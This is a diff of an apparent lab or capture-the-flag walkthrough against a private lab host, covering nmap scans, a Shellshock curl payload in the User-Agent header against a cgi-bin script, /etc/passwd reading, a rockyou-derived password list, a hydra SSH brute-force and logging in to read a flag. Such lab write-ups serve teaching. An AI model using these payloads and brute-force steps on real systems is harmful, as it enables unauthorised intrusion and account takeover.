@@ -1,16 +1,16 @@
 **Part 1 - Active Recon**
 *Scan of ports that are being used by target
 sudo nmap 10.0.5.23 --top-ports 100
-Now that we have found the ports open we want to get more information on them
+* Now that we have found the ports open we want to get more information on them
 sudo nmap 10.0.5.23 -p 22,83 -A
-This gave us the versions of the two services exposed by cupcake
+* This gave us the versions of the two services exposed by cupcake
 
 **Part 2 Dealing with Targets and Scans**
-Install nmaptocsv
+* Install nmaptocsv
 sudo apt update
 sudo apt install python3-pip
 sudo pip install nmaptocsv
-This is the video we followed
+* This is the video we followed
 [Demo Video](https://drive.google.com/file/d/1KbtF767jcQyxHQ86xMZLfo7HRqTY8898/view)
 This will be able to show you how to export a googlesheet of nmap scan data against cupcake it is a lot easier to look at
 
@@ -35,16 +35,16 @@ The results of running ifconfig
 curl -H 'User-Agent: () { :; }; echo ; echo ; /sbin/ifconfig' bash -s :'' http://10.0.5.23/cgi-bin/status
 
 **Part 5 - The Foothold**
-We found a user in our /etc/passwd shell-schock named "samwise" and that who is we are going to target
-From here we want to use zcat command to make a list of possible passwords
+* We found a user in our /etc/passwd shell-schock named "samwise" and that who is we are going to target
+* From here we want to use zcat command to make a list of possible passwords
 zcat /usr/share/wordlists/rockyou.txt.gz| grep -i samwise >> listofpasswords.txt
-Now we are ready for the brute attack using hyrda
+* Now we are ready for the brute attack using hyrda
 sudo hydra -l samwise -P listofpasswords.txt 10.0.5.23 -t 4 ssh
 If this worked you will see login and password of the target
-After this we have to install kali tweaks to be able to ssh into samwise system
+* After this we have to install kali tweaks to be able to ssh into samwise system
 sudo apt-get kali tweaks
 Kali-tweaks -h
-from here you want to go to hardening
+* from here you want to go to hardening
 Once in here you need to star SSH Client in the GUI
-Now we can ssh into the target system using login@hostname then type the password that we cracked.
+* Now we can ssh into the target system using login@hostname then type the password that we cracked.
 From here as part of the assignment to prove we were there we just had to cat user-flag.txt which proves we are in the system.
